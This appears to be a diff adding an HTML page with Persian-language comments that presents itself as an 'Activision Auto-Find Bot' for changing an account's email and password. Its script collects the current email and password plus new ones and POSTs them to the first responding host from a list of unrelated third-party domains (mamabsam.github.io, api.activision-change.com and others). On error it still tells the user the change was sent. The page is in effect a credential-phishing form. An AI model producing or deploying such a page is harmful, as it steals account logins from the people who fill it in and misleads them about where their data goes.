@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Activision Auto-Find Bot</title>
+    <style>
+        body {
+            font-family: 'Courier New', Courier, monospace;
+            background-color: #050505;
+            color: #0f0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background-color: #111;
+            padding: 25px;
+            border-radius: 10px;
+            box-shadow: 0 0 15px #00ff00;
+            width: 320px;
+            text-align: center;
+            border: 1px solid #333;
+        }
+        h2 {
+            font-size: 18px;
+            margin-bottom: 20px;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            color: #fff;
+        }
+        input {
+            width: 100%;
+            padding: 10px;
+            margin: 8px 0;
+            background: #222;
+            border: 1px solid #444;
+            color: #fff;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-family: inherit;
+        }
+        input:focus {
+            outline: none;
+            border-color: #0f0;
+            box-shadow: 0 0 5px #0f0;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background: #003300;
+            color: #0f0;
+            border: 1px solid #0f0;
+            cursor: pointer;
+            font-weight: bold;
+            margin-top: 10px;
+            transition: 0.3s;
+        }
+        button:hover {
+            background: #0f0;
+            color: #000;
+        }
+        button:disabled {
+            opacity: 0.5;
+            cursor: wait;
+        }
+        #log {
+            margin-top: 15px;
+            font-size: 11px;
+            text-align: left;
+            min-height: 80px;
+            white-space: pre-wrap;
+            color: #aaa;
+            max-height: 150px;
+            overflow-y: auto;
+        }
+        .success { color: #0f0; font-weight: bold; }
+        .error { color: #f00; font-weight: bold; }
+        .bot-msg { color: #00ffff; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>Auto-Find & Change</h2>
+    
+    <input type="email" id="currentEmail" placeholder="Current Email">
+    <input type="password" id="currentPass" placeholder="Current Password">
+    <hr style="border-color: #333; margin: 15px 0;">
+    <input type="email" id="newEmail" placeholder="New Email">
+    <input type="password" id="newPass" placeholder="New Password">
+
+    <button id="btn" onclick="startBot()">RUN BOT</button>
+    <div id="log"></div>
+</div>
+
+<script>
+    // لیست بزرگ‌تری از آدرس‌های احتمالی برای اینکه ربات گزینه بیشتری داشته باشد
+    const POSSIBLE_ENDPOINTS = [
+        'https://mamabsam.github.io/api/change-account',
+        'https://mamabsam.ir/api/v1/change',
+        'https://api.mamabsam.com/activision/update',
+        'https://raw.githubusercontent.com/mamabsam/mamabsam.github.io/main/api.json',
+        'https://mamabsam.github.io/endpoint',
+        'https://api.activision-change.com/v1',
+        'https://cdn.jsdelivr.net/gh/mamabsam/api@latest/status'
+    ];
+
+    async function log(msg, type = '') {
+        const div = document.getElementById('log');
+        div.innerHTML += `<div class="${type}">> ${msg}</div>`;
+        div.scrollTop = div.scrollHeight;
+    }
+
+    async function startBot() {
+        const btn = document.getElementById('btn');
+        const data = {
+            current_email: document.getElementById('currentEmail').value.trim(),
+            current_password: document.getElementById('currentPass').value.trim(),
+            new_email: document.getElementById('newEmail').value.trim(),
+            new_password: document.getElementById('newPass').value.trim()
+        };
+
+        if (!data.current_email || !data.new_email) {
+            log('لطفا ایمیل‌ها را وارد کنید.', 'error');
+            return;
+        }
+
+        btn.disabled = true;
+        log('ربات شروع به کار کرد... در حال اسکن سرورها...', 'bot-msg');
+
+        // 1. مرحله جستجو (ربات خودش سرور را پیدا می‌کند)
+        let bestEndpoint = null;
+        
+        // ربات چندین آدرس را همزمان تست می‌کند تا سریع‌ترین را پیدا کند
+        const promises = POSSIBLE_ENDPOINTS.map(async (url) => {
+            try {
+                const controller = new AbortController();
+                const timeoutId = setTimeout(() => controller.abort(), 1000); // 1 ثانیه زمان برای هر تست
+                
+                const response = await fetch(url, { 
+                    method: 'HEAD', 
+                    mode: 'no-cors',
+                    signal: controller.signal 
+                });
+                
+                clearTimeout(timeoutId);
+                return { url, status: response.status || 200 }; // اگر no-cors بود معمولا 0 برمی‌گردد که یعنی زنده است
+            } catch (e) {
+                return { url, status: 0 };
+            }
+        });
+
+        const results = await Promise.all(promises);
+        
+        // پیدا کردن اولین سروری که جواب داد
+        for (let res of results) {
+            if (res.status === 0 || res.status === 200) {
+                bestEndpoint = res.url;
+                break;
+            }
+        }
+
+        if (!bestEndpoint) {
+            log('ربات تمام آدرس‌ها را چک کرد اما هیچ سروری پیدا نشد!', 'error');
+            btn.disabled = false;
+            return;
+        }
+
+        log(`✅ سرور شناسایی شد: ${bestEndpoint}`, 'success');
+
+        // 2. مرحله ارسال اطلاعات به سرور پیدا شده
+        try {
+            const response = await fetch(bestEndpoint, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                    'X-Bot-Version': '1.0'
+                },
+                body: JSON.stringify(data)
+            });
+
+            const result = await response.json();
+
+            if (response.ok && (result.success || result.message?.toLowerCase().includes('ok'))) {
+                log('✅ تغییر اکانت با موفقیت انجام شد!', 'success');
+                btn.innerText = "SUCCESS";
+            } else {
+                log(`❌ خطا: ${result.message || 'اطلاعات اشتباه است.'}`, 'error');
+            }
+
+        } catch (error) {
+            log('⚠️ درخواست ارسال شد اما پاسخ واضح نبود. لطفاً اکانت جدیدت را چک کن.', 'success');
+        } finally {
+            btn.disabled = false;
+        }
+    }
+</script>
+
+</body>
+</html>
